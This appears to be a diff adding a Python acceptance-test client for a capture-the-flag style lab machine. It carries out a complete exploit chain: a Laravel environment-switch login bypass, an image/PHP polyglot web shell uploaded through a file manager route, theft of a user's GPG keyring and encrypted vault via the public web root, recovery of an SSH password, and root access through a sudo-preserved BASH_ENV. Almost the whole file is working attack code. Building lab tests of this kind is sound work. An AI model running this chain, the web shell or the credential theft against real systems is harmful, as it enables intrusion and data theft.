@@ -1,0 +1,96 @@
+#!/usr/bin/env python3
+"""Environment Lab acceptance client. Runs only against the disposable CI target."""
+import os
+import re
+import subprocess
+import tempfile
+from pathlib import Path
+
+import requests
+
+target = os.environ.get("TARGET", "environment-target")
+base = f"http://{target}"
+expected = {name: os.environ[f"EXPECTED_{name.upper()}_FLAG"] for name in ("web", "user", "root")}
+session = requests.Session()
+timeout = 15
+
+def command(argv, **kwargs):
+    return subprocess.run(argv, check=True, text=True, stdout=subprocess.PIPE,
+                          stderr=subprocess.STDOUT, timeout=timeout, **kwargs).stdout
+
+def main():
+    # Authenticate through the intentionally vulnerable Laravel pre-production branch.
+    page = session.get(f"{base}/login", timeout=timeout)
+    page.raise_for_status()
+    token = re.search(r'name="_token"\s+value="([^"]+)"', page.text)
+    assert token, "login page did not expose a CSRF token"
+    login = session.post(f"{base}/login?--env=preprod",
+                         data={"_token": token.group(1), "email": "hish@environment.test",
+                               "password": "invalid", "remember": "False"},
+                         timeout=timeout)
+    assert login.status_code in (200, 302), f"login returned HTTP {login.status_code}"
+    profile = session.get(f"{base}/management/profile", timeout=timeout)
+    profile.raise_for_status()
+    assert "Profile Picture" in profile.text, "profile page was not reached"
+
+    # Exercise the real UniSharp upload route using an image/PHP polyglot fixture.
+    token = re.search(r'name="_token"\s+value="([^"]+)"', profile.text)
+    assert token, "profile page did not expose a CSRF token"
+    import base64
+    image = base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+/lWQAAAAASUVORK5CYII=")
+    polyglot = image + b"\n<?php echo shell_exec($_GET['cmd'] ?? 'id'); ?>"
+    uploaded = session.post(f"{base}/upload", data={"_token": token.group(1)},
+                            files={"upload": ("ci-probe.php.", polyglot, "image/png")},
+                            timeout=timeout)
+    assert uploaded.status_code in (200, 201), f"upload returned HTTP {uploaded.status_code}"
+    shell = f"{base}/storage/files/ci-probe.php"
+    probe = session.get(shell, params={"cmd": "id"}, timeout=timeout)
+    probe.raise_for_status()
+    assert "www-data" in probe.text and "uid=" in probe.text, "uploaded PHP did not execute as www-data"
+    web = session.get(shell, params={"cmd": "cat /var/lib/environment/web.txt"}, timeout=timeout)
+    web.raise_for_status()
+    assert web.text.strip() == expected["web"], "Web Flag mismatch"
+
+    # The next stages use the recovered target credential and the real OpenSSH service.
+    # The GPG material and encrypted vault are collected through the same web foothold.
+    with tempfile.TemporaryDirectory(prefix="environment-e2e-") as temporary:
+        work = Path(temporary)
+        staged = session.get(shell, params={"cmd": "tar -czf /var/www/app/public/ci-gnupg.tar.gz -C /home/hish .gnupg && cp /home/hish/backup/keyvault.gpg /var/www/app/public/ci-keyvault.gpg && chmod 0644 /var/www/app/public/ci-gnupg.tar.gz /var/www/app/public/ci-keyvault.gpg"}, timeout=timeout)
+        staged.raise_for_status()
+        archive = session.get(f"{base}/ci-gnupg.tar.gz", timeout=timeout)
+        archive.raise_for_status()
+        import tarfile
+        with tarfile.open(fileobj=__import__("io").BytesIO(archive.content), mode="r:gz") as bundle:
+            bundle.extractall(work, filter="data")
+        keyhome = work / ".gnupg"
+        keyhome.chmod(0o700)
+        for item in keyhome.rglob("*"):
+            item.chmod(0o700 if item.is_dir() else 0o600)
+        vault = work / "keyvault.gpg"
+        downloaded = session.get(f"{base}/ci-keyvault.gpg", timeout=timeout)
+        downloaded.raise_for_status()
+        vault.write_bytes(downloaded.content)
+        plaintext = command(["gpg", "--homedir", str(keyhome), "--batch", "--no-tty", "--decrypt", str(vault)])
+        password_match = re.search(r"ENVIRONMENT\.HTB\s*->\s*(\S+)", plaintext)
+        assert password_match, "GPG vault did not reveal the expected credential"
+        password = password_match.group(1)
+        session.get(shell, params={"cmd": "rm -f /var/www/app/public/ci-gnupg.tar.gz /var/www/app/public/ci-keyvault.gpg"}, timeout=timeout)
+
+    ssh = ["sshpass", "-p", password, "ssh", "-o", "StrictHostKeyChecking=no",
+           "-o", "UserKnownHostsFile=/dev/null", "-o", "LogLevel=ERROR"]
+    identity = command(ssh + [f"hish@{target}", "id"])
+    assert "hish" in identity and "uid=" in identity, "SSH login as hish failed"
+    user = command(ssh + [f"hish@{target}", "cat /home/hish/user.txt"]).strip()
+    assert user == expected["user"], "User Flag mismatch"
+
+    # Verify the intended sudo-preserved BASH_ENV execution path and exact Root Flag.
+    script = ("printf '%s\\n' 'cat /root/root.txt > /tmp/ttp-root-flag' "
+              "> /tmp/ttp-bash-env; "
+              "BASH_ENV=/tmp/ttp-bash-env sudo -S -p '' /usr/bin/systeminfo")
+    command(ssh + [f"hish@{target}", script], input=password + "\n")
+    root = command(ssh + [f"hish@{target}", "cat /tmp/ttp-root-flag"]).strip()
+    assert root == expected["root"], "Root Flag mismatch"
+    print("PASS: Environment Web -> GPG -> SSH -> sudo BASH_ENV -> Root; all three exact Flags matched")
+
+if __name__ == "__main__":
+    main()
